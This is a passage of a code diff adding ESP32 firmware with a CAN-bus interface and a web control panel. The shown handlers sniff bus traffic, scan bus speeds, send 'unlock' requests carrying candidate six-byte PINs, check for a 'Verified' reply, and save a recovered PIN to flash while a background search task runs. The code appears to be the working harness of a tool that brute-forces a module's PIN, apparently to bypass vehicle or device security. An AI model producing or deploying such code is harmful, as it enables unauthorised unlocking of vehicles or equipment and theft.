+  server.send(200, "text/plain", result);
+}
+
+static void handleListen() {
+  holdBus();
+  String result = "Listen 5s\n";
+  uint32_t t0 = millis();
+  int count = 0;
+  while (millis() - t0 < 5000 && count < 30) {
+    twai_message_t r;
+    if (twai_receive(&r, pdMS_TO_TICKS(100)) != ESP_OK) continue;
+    count++;
+    rxCount++;
+    result += hexFrame(r) + "\n";
+  }
+  result += "Total: " + String(count) + "\n";
+  releaseBus();
+  server.send(200, "text/plain", result);
+}
+
+static void handleSpeedScan() {
+  holdBus();
+  String result = "Speed scan\n";
+  const uint32_t speeds[] = {125000, 250000, 500000, 1000000};
+  const char* names[] = {"125k", "250k", "500k", "1M"};
+  for (int i = 0; i < 4; i++) {
+    twai_stop();
+    twai_driver_uninstall();
+    delay(30);
+    twai_general_config_t g = TWAI_GENERAL_CONFIG_DEFAULT(CAN_TX_PIN, CAN_RX_PIN, TWAI_MODE_NORMAL);
+    twai_timing_config_t t = TWAI_TIMING_CONFIG_500KBITS();
+    if (speeds[i] == 125000) t = TWAI_TIMING_CONFIG_125KBITS();
+    else if (speeds[i] == 250000) t = TWAI_TIMING_CONFIG_250KBITS();
+    else if (speeds[i] == 1000000) t = TWAI_TIMING_CONFIG_1MBITS();
+    twai_filter_config_t f = TWAI_FILTER_CONFIG_ACCEPT_ALL();
+    int rx = 0;
+    if (twai_driver_install(&g, &t, &f) == ESP_OK && twai_start() == ESP_OK) {
+      uint32_t t0 = millis();
+      while (millis() - t0 < 700) {
+        twai_message_t r;
+        if (twai_receive(&r, pdMS_TO_TICKS(40)) == ESP_OK) rx++;
+      }
+      result += String(names[i]) + ": " + String(rx) + "\n";
+    } else {
+      result += String(names[i]) + ": init failed\n";
+    }
+  }
+  twai_stop();
+  twai_driver_uninstall();
+  delay(30);
+  result += initCAN() ? "Restored 500k\n" : "500k restore failed\n";
+  releaseBus();
+  server.send(200, "text/plain", result);
+}
+
+static void handleTestFrame() {
+  holdBus();
+  uint8_t logical[6] = {0, 0, 0, 0, 0, 0};
+  Attempt a;
+  String result = "Test request 50 BE + 00 00 00 00 00 00\n";
+  if (!sendUnlock(logical, &a, true, true)) result += "TX failed\n";
+  else {
+    result += "Gap " + String(a.gap) + " us\n";
+    if (a.got) {
+      result += "Reply id " + String(a.id, HEX) + " ";
+      for (int i = 0; i < 8; i++) {
+        if (a.reply[i] < 16) result += "0";
+        result += String(a.reply[i], HEX);
+      }
+      result += a.unlocked ? "\nVerified\n" : "\nNot the PIN\n";
+    } else {
+      result += "No id 0x3 reply\n";
+    }
+  }
+  releaseBus();
+  server.send(200, "text/plain", result);
+}
+
+static void loadCfg() {
+  prefs.begin("cfg", true);
+  algoMode = prefs.getInt("alg2", 1);
+  shuffleIdx = prefs.getInt("shuffle", 1);
+  calcBytes = prefs.getInt("nbyte", 3);
+  simpleSamples = prefs.getInt("samples", 8);
+  sampleScale = prefs.getInt("scale", 20);
+  logSize = prefs.getInt("logsize", 10000);
+  savedPin = prefs.getString("pin", "");
+  prefs.end();
+  if (shuffleIdx < 0 || shuffleIdx > 3) shuffleIdx = 1;
+  if (calcBytes < 2 || calcBytes > 4) calcBytes = 3;
+  if (simpleSamples < 1 || simpleSamples > 50) simpleSamples = 8;
+  if (sampleScale < 1 || sampleScale > 100) sampleScale = 20;
+}
+
+static void saveCfg() {
+  prefs.begin("cfg", false);
+  prefs.putInt("alg2", algoMode);
+  prefs.putInt("shuffle", shuffleIdx);
+  prefs.putInt("nbyte", calcBytes);
+  prefs.putInt("samples", simpleSamples);
+  prefs.putInt("scale", sampleScale);
+  prefs.putInt("logsize", logSize);
+  prefs.end();
+}
+
+static void handleSaveSettings() {
+  searching = false;
+  if (server.hasArg("algo")) algoMode = server.arg("algo").toInt() ? 1 : 0;
+  if (server.hasArg("bytes")) calcBytes = constrain(server.arg("bytes").toInt(), 2, 4);
+  if (server.hasArg("samples")) simpleSamples = constrain(server.arg("samples").toInt(), 1, 50);
+  if (server.hasArg("scale")) sampleScale = constrain(server.arg("scale").toInt(), 1, 100);
+  if (server.hasArg("shuffle")) shuffleIdx = constrain(server.arg("shuffle").toInt(), 0, 3);
+  int newLog = logSize;
+  if (server.hasArg("logsize")) newLog = constrain(server.arg("logsize").toInt(), 100, 10000);
+  bool ok = true;
+  if (newLog != logSize) ok = allocLog(newLog);
+  saveCfg();
+  server.send(200, "text/plain", ok ? "Settings saved" : "Settings saved, log size unchanged");
+}
+
+static void handleResetWiFi() {
+  prefs.begin("wifi", false);
+  prefs.clear();
+  prefs.end();
+  wifiConfigured = false;
+  server.send(200, "text/plain", "WiFi cleared, rebooting");
+  delay(400);
+  ESP.restart();
+}
+
+static void startRadio(bool canOk) {
+  WiFi.mode(WIFI_AP_STA);
+  WiFi.softAP(SETUP_SSID, SETUP_PASS);
+  if (wifiConfigured && homeSSID.length()) {
+    WiFi.begin(homeSSID.c_str(), homePASS.c_str());
+    uint8_t t = 0;
+    while (WiFi.status() != WL_CONNECTED && t < 16) {
+      delay(250);
+      t++;
+    }
+  }
+  if (!canOk) setStatus("CAN error");
+  else if (WiFi.status() == WL_CONNECTED) setStatus("Ready");
+  else setStatus("AP ready");
+}
+
+void setup() {
+  Serial.begin(115200);
+  delay(200);
+
+  prefs.begin("wifi", true);
+  wifiConfigured = prefs.getBool("ok", false);
+  if (wifiConfigured) {
+    homeSSID = prefs.getString("ssid", "");
+    homePASS = prefs.getString("pass", "");
+  }
+  prefs.end();
+
+  loadCfg();
+  if (!allocLog(logSize)) setStatus("Log alloc failed");
+
+  bool canOk = initCAN();
+  if (!canOk) setStatus("CAN error");
+
+  startRadio(canOk);
+
+  server.on("/", handleRoot);
+  server.on("/scan", handleScan);
+  server.on("/savewifi", HTTP_POST, handleSaveWiFi);
+  server.on("/status", handleStatus);
+  server.on("/start", handleStart);
+  server.on("/stop", handleStop);
+  server.on("/export", handleExport);
+  server.on("/info", handleInfo);
+  server.on("/listen", handleListen);
+  server.on("/speedscan", handleSpeedScan);
+  server.on("/testframe", handleTestFrame);
+  server.on("/setalgo", handleSetAlgo);
+  server.on("/savesettings", handleSaveSettings);
+  server.on("/resetwifi", handleResetWiFi);
+  server.begin();
+
+  xTaskCreatePinnedToCore(searchTask, "search", 16384, NULL, 1, NULL, 1);
+}
+
+void loop() {
+  server.handleClient();
+  if (pinSavePending) {
+    pinSavePending = false;
+    char txt[20];
+    snprintf(txt, sizeof(txt), "%02X %02X %02X %02X %02X %02X",
+             wirePin[0], wirePin[1], wirePin[2], wirePin[3], wirePin[4], wirePin[5]);
+    savedPin = txt;
+    prefs.begin("cfg", false);
+    prefs.putString("pin", savedPin);
+    prefs.end();
+  }
+  delay(2);
+}
